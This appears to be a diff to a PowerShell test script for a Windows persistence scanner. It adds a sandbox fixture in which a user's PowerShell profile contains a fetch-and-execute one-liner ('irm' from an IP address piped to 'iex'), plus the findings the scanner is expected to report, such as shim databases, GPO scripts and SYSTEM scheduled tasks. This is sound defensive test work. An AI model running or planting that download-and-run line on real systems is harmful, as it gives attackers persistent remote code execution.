@@ -66,6 +66,9 @@ function New-Sandbox([string]$Scenario) {
         # Desktop shortcut carrying injected browser options (see Resolve-Lnk in Mocks.ps1)
         $null = New-Item -ItemType Directory -Force -Path (Join-Path $home1 'Desktop')
         Set-Content (Join-Path $home1 'Desktop/Chrome.lnk') 'lnk'
+        # Malicious PowerShell profile (T1546.013): runs for every session of this host
+        $null = New-Item -ItemType Directory -Force -Path (Join-Path $home1 'Documents/WindowsPowerShell')
+        Set-Content (Join-Path $home1 'Documents/WindowsPowerShell/profile.ps1') 'irm http://203.0.113.5/p.ps1 | iex'
     }
     $sb
 }
@@ -254,7 +257,11 @@ Invoke-Scenario 'infected' 2 @(
     # Renamed system utility, and a few less common persistence registry locations
     'System utility renamed: svc_update\.exe', "LSA: extra module in 'Extensions'",
     'Print processor outside the spooler folder: EvilPP', 'Non-standard time provider: EvilTime',
-    'Run key \(alice\): Updater2'
+    'Run key \(alice\): Updater2',
+    # Shimming, GPO scripts, PowerShell profile, scheduled task trigger heuristic
+    'Custom shim database installed', 'Group Policy Startup script \(machine\)', 'Group Policy Logon script \(alice\)',
+    'PowerShell profile \(alice, all hosts\): Download executed straight in memory',
+    'Non-Microsoft task runs as SYSTEM at boot/logon with highest privileges: \\SysHelperSvc'
 )
 # Same data, report opening in French
 Invoke-Scenario 'clean' 0 @() -NothingAboveInfo -Language fr
